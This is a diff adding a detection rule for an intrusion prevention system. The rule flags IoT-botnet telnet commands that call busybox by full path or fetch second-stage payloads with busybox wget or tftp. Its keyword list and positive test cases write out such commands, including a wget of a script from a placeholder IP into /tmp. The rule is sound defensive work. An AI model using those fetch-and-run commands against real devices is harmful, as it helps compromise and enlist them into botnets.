@@ -1,0 +1,45 @@
+title: Telnet Botnet Shell Command
+id: 5f1a2b30-0016-4c00-9a01-soc0000000016
+status: experimental
+description: >
+  Shell commands an IoT botnet sends after a telnet login: invoking busybox
+  by its full path to check what the device can run, and fetching a second
+  stage with busybox's own wget or tftp. Interactive users run `ls`, not
+  `/bin/busybox ls`; the full path is the bot checking for a known binary.
+
+  Experimental, so alert-only on the IPS until it has seen real traffic.
+references:
+  - https://attack.mitre.org/techniques/T1059/004/
+author: DaaneshB
+date: 2026/12/14
+logsource:
+  category: network
+  product: telnet
+detection:
+  keywords:
+    - "/bin/busybox"
+    - "busybox wget"
+    - "busybox tftp"
+  condition: keywords
+falsepositives:
+  - Embedded-device administrators scripting against busybox by full path.
+level: high
+tags:
+  - attack.t1059
+  - attack.ta0002
+x-soc-platform:
+  attack_class: cmd_injection
+  targets: ["ips"]
+  ports: [23, 2323]
+  legacy_rule_names: {}
+  tests:
+    positive:
+      - "/bin/busybox ECCHI"
+      - "cd /tmp; busybox wget http://198.51.100.9/x.sh"
+      - "busybox tftp -g -r x 198.51.100.9"
+      # Reaches the rule through the decoder, not by containing the keyword.
+      - "%2Fbin%2Fbusybox ECCHI"
+    negative:
+      - "ls -la"
+      - "cat /proc/cpuinfo"
+      - "GET /docs/busybox-guide HTTP/1.1"
